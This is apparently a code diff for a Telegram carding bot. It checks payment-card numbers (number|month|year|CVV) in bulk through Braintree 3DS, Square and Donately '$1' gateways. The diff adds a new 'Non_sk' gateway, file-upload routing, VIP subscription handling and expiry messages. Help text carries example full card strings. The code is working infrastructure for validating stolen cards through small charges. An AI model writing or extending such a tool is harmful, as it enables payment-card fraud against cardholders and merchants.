-    try: await bot.edit_message_text(premium_emoji("🧪 To check a card, type:\n<code>/sq [card]</code>\n\nExample:\n<code>/sq 5405344138117744|05|2027|775</code>"), call.message.chat.id, call.message.message_id)
+    text = premium_emoji("🧪 To check a card, type:\n<code>/sq [card]</code>\n\nExample:\n<code>/sq 5405344138117744|05|2027|775</code>")
+    rows = [[{"text": "Back", "callback_data": "check_panel"}]]
+    await safe_edit(call, text, rows)
+
+@bot.callback_query_handler(func=lambda call: call.data == "check_ns")
+async def check_ns_cb(call):
+    try: await bot.answer_callback_query(call.id)
     except Exception: pass
+    text = premium_emoji("🧪 To check a card, type:\n<code>/ns [card]</code>\n\nExample:\n<code>/ns 5488979406929815|12|2028|750</code>")
+    rows = [[{"text": "Back", "callback_data": "check_panel"}]]
+    await safe_edit(call, text, rows)
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("stop_mass_"))
 async def stop_mass_callback(call):
@@ -1755,16 +2154,17 @@ async def handle_file_panel(message):
         for line in lines: count += len(extract_cards_from_text(line))
         if uid not in ADMINS and uid in VIP_USERS and VIP_USERS[uid] > time.time():
             if count > VIP_FILE_LIMIT:
-                await bot.reply_to(message, premium_emoji(f"❌ Max {VIP_FILE_LIMIT} cards for VIP!\n📊 Your file: {count}"))
+                await bot.reply_to(message, premium_emoji(f"❌ Max {VIP_FILE_LIMIT} cards for VIP!\n📊 Your file: <code>{count}</code>"))
                 try: os.remove(fp)
                 except Exception: pass
                 return
         pending_files[uid] = {"file_path": fp, "chat_id": chat_id, "ts": time.time()}
         rows = [
-            [{"text": "Braintree 3DS", "callback_data": "gateway_braintree", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}],
-            [{"text": "Square 1$", "callback_data": "gateway_square", "style": "success", "icon_custom_emoji_id": PREMIUM_EMOJI_IDS["BOT"]}],
+            [{"text": "Braintree 3DS", "callback_data": "gateway_braintree"}],
+            [{"text": "Square 1$", "callback_data": "gateway_square"}],
+            [{"text": "Non_sk 1$", "callback_data": "gateway_ns"}],
         ]
-        await bot.reply_to(message, premium_emoji(f"📁 File Received!\n💳 Cards: {count}\n\nChoose gateway:"), reply_markup=kb(rows))
+        await bot.reply_to(message, premium_emoji(f"📁 File Received!\n💳 Cards: <code>{count}</code>\n\nChoose gateway:"), reply_markup=kb(rows))
     except Exception as e:
         await bot.reply_to(message, premium_emoji(f"❌ Error: {e}"))
 
@@ -1787,11 +2187,12 @@ async def gateway_callback(call):
     chat_id = pending_files[uid]["chat_id"]
     try: await bot.edit_message_text(premium_emoji(f"✅ {gtype.upper()} selected! Processing..."), call.message.chat.id, call.message.message_id)
     except Exception: pass
-    gm = {"braintree": "Braintree 3DS", "square": "Square 1$"}
+    gm = {"braintree": "Braintree 3DS", "square": "Square 1$", "ns": "Non_sk 1$"}
     gname = gm.get(gtype, "Unknown")
     try:
         if gtype == "braintree": await process_braintree_file(fp, chat_id, gname, un)
         elif gtype == "square": await process_square_file(fp, chat_id, gname, un)
+        elif gtype == "ns": await process_donately_file(fp, chat_id, gname, un)
     except Exception as e:
         try: await bot.send_message(chat_id, premium_emoji(f"❌ Processing error: {e}"))
         except Exception: pass
@@ -1850,7 +2251,7 @@ async def ban_user(message):
     add_ban(target)
     await bot.reply_to(message, premium_emoji(f"✅ User <code>{target}</code> banned."))
     try:
-        await bot.send_message(target, premium_emoji(BAN_REPLY_TEXT))
+        await bot.send_message(target, BAN_REPLY_TEXT)
     except Exception:
         pass
 
@@ -1872,12 +2273,12 @@ async def unban_user(message):
     except Exception:
         pass
 
-@bot.message_handler(commands=['addprm'])
-async def add_prm(message):
+@bot.message_handler(commands=['addpm', 'addprm'])
+async def add_pm(message):
     if not _is_admin(message): return
     args = message.text.split()[1:]
     if len(args) < 2:
-        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/addprm [id or @username] [days]</code>")); return
+        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/addpm [id or @username] [days]</code>")); return
     target, err = await resolve_target_user(message, args[0])
     if not target:
         await bot.reply_to(message, premium_emoji(f"❌ Could not resolve user: {err}")); return
@@ -1887,14 +2288,15 @@ async def add_prm(message):
     except Exception:
         await bot.reply_to(message, premium_emoji("❌ Invalid number of days.")); return
     VIP_USERS[target] = int(time.time()) + days * 86400
-    await bot.reply_to(message, premium_emoji(f"✅ VIP added for <code>{target}</code> for <code>{days}</code> days."))
+    expiry_dt = datetime.fromtimestamp(VIP_USERS[target]).strftime("%Y-%m-%d %H:%M")
+    await bot.reply_to(message, premium_emoji(f"✅ VIP added for <code>{target}</code> for <code>{days}</code> days.\n📅 Expires: <code>{expiry_dt}</code>"))
 
-@bot.message_handler(commands=['rmprm'])
-async def remove_prm(message):
+@bot.message_handler(commands=['rmpm', 'rmprm', 'rmadd'])
+async def remove_pm(message):
     if not _is_admin(message): return
     args = message.text.split()[1:]
     if not args:
-        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/rmprm [id or @username]</code>")); return
+        await bot.reply_to(message, premium_emoji("💡 Usage: <code>/rmpm [id or @username]</code>")); return
     target, err = await resolve_target_user(message, args[0])
     if not target:
         await bot.reply_to(message, premium_emoji(f"❌ Could not resolve user: {err}")); return
@@ -1929,9 +2331,16 @@ async def code_command(message):
         await bot.reply_to(message, premium_emoji("❌ This code has reached its maximum uses.")); return
     if message.from_user.id in VIP_USERS and VIP_USERS[message.from_user.id] > time.time():
         await bot.reply_to(message, premium_emoji("❌ You already have an active VIP subscription.")); return
-    VIP_USERS[message.from_user.id] = int(time.time()) + cd["duration"] * 86400
+    duration = cd["duration"]
+    expiry_ts = int(time.time()) + duration * 86400
+    VIP_USERS[message.from_user.id] = expiry_ts
     cd["used"] += 1
-    await bot.reply_to(message, premium_emoji(f"🚀 VIP activated for <code>{cd['duration']}</code> days."))
+    expiry_dt = datetime.fromtimestamp(expiry_ts).strftime("%Y-%m-%d %H:%M")
+    await bot.reply_to(message, premium_emoji(
+        f"✅ Code redeemed successfully\n"
+        f"💎 VIP is now active\n"
+        f"📅 Expires: <code>{expiry_dt}</code>"
+    ))
 
 # ==================== Cleanup ====================
 async def cleanup_task():
